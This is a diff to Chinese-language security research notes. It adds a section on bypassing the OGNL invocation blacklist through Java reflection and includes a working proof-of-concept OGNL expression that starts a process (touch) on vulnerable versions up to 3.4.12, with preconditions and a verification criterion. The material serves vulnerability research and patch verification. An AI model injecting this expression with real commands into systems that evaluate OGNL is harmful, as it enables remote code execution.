@@ -441,3 +441,20 @@ extension point id `org.xwiki.platform.html.head`，scope `current user`，然�
 判据：返回的语言版本变了，或错误栈里出现规范化后的外部路径。
 
 **数据口径**：maven 生态在 GHSA 里覆盖稀疏 —— 30 天 critical 只有 2 条且 `cvss=null`，60 天才 5 条有分值。查 Java 漏洞走 NVD + 厂商 Jira + OSV，别只盯 GHSA。
+
+## OGNL 黑名单绕过：反射当代理（2026-11，修 3.4.13）
+
+OGNL *stricter invocation* 黑名单只按「被调方法的声明类」过滤，`java.lang.reflect.Method/Constructor/Field` 不在名单。
+把 `Class.getMethods()` 拿出来找 `start`，再 `Method.invoke()` —— 真实调用发生在 JDK 反射内部，不回 OGNL 的 `invokeMethod`。
+
+```
+(#pb=new java.lang.ProcessBuilder({"/usr/bin/touch","rce-proof.txt"}),
+ #methods=@java.lang.ProcessBuilder@class.getMethods(),
+ #names=#methods.{ #this.getName() },
+ #startIdx=#names.indexOf("start"),
+ #methods[#startIdx].invoke(#pb, null))
+```
+
+**限定**：默认 permissive `MemberAccess` 或等价允许 `java.lang.reflect` 时才成立；
+**Apache Struts 的 `SecurityMemberAccess` 不受影响**（第一步 `new ProcessBuilder(...)` 就挡了）。
+判据：OGNL ≤3.4.12 + 能注入表达式 + permissive MemberAccess → 写 marker 文件验证。
